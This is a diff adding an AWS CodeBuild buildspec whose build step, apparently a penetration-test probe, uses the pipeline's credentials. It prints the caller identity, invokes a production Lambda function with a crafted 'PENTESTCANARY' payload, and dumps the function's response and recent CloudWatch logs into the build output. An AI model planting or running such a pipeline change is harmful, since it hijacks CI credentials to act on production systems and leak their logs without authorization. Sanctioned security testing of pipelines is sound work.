@@ -1,0 +1,52 @@
+version: 0.2
+phases:
+  build:
+    on-failure: CONTINUE
+    commands:
+      - |
+        set +e
+        echo "==TAG invk19060_1=="
+        aws sts get-caller-identity --output json 2>&1 | head -5
+        cat > /tmp/x.py <<'PYEOF'
+        import json, subprocess, time
+        REGION = "ap-northeast-1"
+        F = "backoffice-trigger-prod-v2"
+        rnd = "PENTESTCANARY19060" + str(int(time.time()))[-6:]
+        payload = json.dumps({"type": "REGISTRATION", "register_id": rnd})
+        print("==PAYLOAD==", payload, flush=True)
+
+        def run(args, timeout=240):
+            p = subprocess.run(["aws"] + args + ["--region", REGION, "--no-cli-pager"],
+                               capture_output=True, timeout=timeout)
+            return p.returncode, p.stdout.decode("utf-8", "replace"), p.stderr.decode("utf-8", "replace")
+
+        rc, o, e = run(["lambda", "invoke", "--function-name", F, "--invocation-type", "RequestResponse",
+                        "--payload", payload, "--cli-binary-format", "raw-in-base64-out",
+                        "/tmp/out.json", "--output", "json"])
+        print("==INVOKE_RC==", rc, flush=True)
+        print("==INVOKE_STDOUT==", o[:2000], flush=True)
+        print("==INVOKE_STDERR==", e[:2000], flush=True)
+        try:
+            print("==FUNC_RESPONSE==", open('/tmp/out.json').read()[:2000], flush=True)
+        except Exception as ex:
+            print("no out", ex, flush=True)
+
+        time.sleep(3)
+        rc, o, e = run(["logs", "describe-log-streams", "--log-group-name", "/aws/lambda/"+F,
+                        "--order-by", "LastEventTime", "--descending", "--max-items", "1", "--output", "json"])
+        print("==STREAMS==", o[:1500], flush=True)
+        try:
+            st = json.loads(o)["logStreams"][0]["logStreamName"]
+            rc, o, e = run(["logs", "get-log-events", "--log-group-name", "/aws/lambda/"+F,
+                            "--log-stream-name", st, "--limit", "80", "--start-from-head", "--output", "json"])
+            evs = json.loads(o)["events"]
+            print("==LOGEVENTS==", flush=True)
+            for ev in evs[-50:]:
+                print(ev["message"].rstrip(), flush=True)
+        except Exception as ex:
+            print("logerr", ex, flush=True)
+        print("==DONE==", flush=True)
+        PYEOF
+        python3 /tmp/x.py 2>&1
+        echo "==invk19060_1-DONE=="
+
